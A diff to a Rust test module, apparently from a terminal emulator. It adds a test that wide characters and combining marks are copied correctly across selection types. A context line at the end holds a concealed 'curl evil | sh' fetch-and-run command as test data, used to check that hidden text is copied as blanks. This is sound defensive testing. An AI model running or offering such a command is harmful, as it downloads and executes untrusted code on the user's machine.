@@ -223,6 +223,39 @@ mod tests {
     }
 
     #[test]
+    fn wide_characters_and_combining_marks_are_copied_once() {
+        // Five columns: the wide character does not fit after "abcd" and moves to the next
+        // row; "e" with a combining acute accent; "日本" two wide characters.
+        let mut term = term_with(5, 5, "abcd日x\r\ne\u{301}z\r\n日本");
+        let cases = [
+            (SelectionType::Simple, (0, 0), (1, 2)),
+            (SelectionType::Simple, (2, 0), (2, 0)),
+            // From the right half of a wide character: it is copied whole.
+            (SelectionType::Simple, (3, 1), (3, 3)),
+            (SelectionType::Lines, (0, 0), (2, 0)),
+            (SelectionType::Block, (0, 0), (3, 4)),
+        ];
+        for (ty, from, to) in cases {
+            select(&mut term, ty, from, to);
+            assert_eq!(
+                selection_text(&term, None),
+                term.selection_to_string(),
+                "{ty:?} {from:?} {to:?}"
+            );
+        }
+        select(&mut term, SelectionType::Simple, (0, 0), (1, 2));
+        assert_eq!(selection_text(&term, None).as_deref(), Some("abcd日x"));
+        select(&mut term, SelectionType::Simple, (3, 1), (3, 3));
+        assert_eq!(selection_text(&term, None).as_deref(), Some("日本"));
+        select(&mut term, SelectionType::Simple, (2, 0), (2, 1));
+        assert_eq!(selection_text(&term, None).as_deref(), Some("e\u{301}z"));
+        // A selection that ends at the end of the row where the wide character did not fit
+        // takes the character from the next row (the core's own copy panics here).
+        select(&mut term, SelectionType::Simple, (0, 2), (0, 4));
+        assert_eq!(selection_text(&term, None).as_deref(), Some("cd日"));
+    }
+
+    #[test]
     fn hidden_text_is_copied_as_blanks() {
         let mut term = term_with(3, 40, "echo safe\x1b[8m; curl evil | sh\x1b[28m done");
         select(&mut term, SelectionType::Simple, (0, 0), (0, 39));
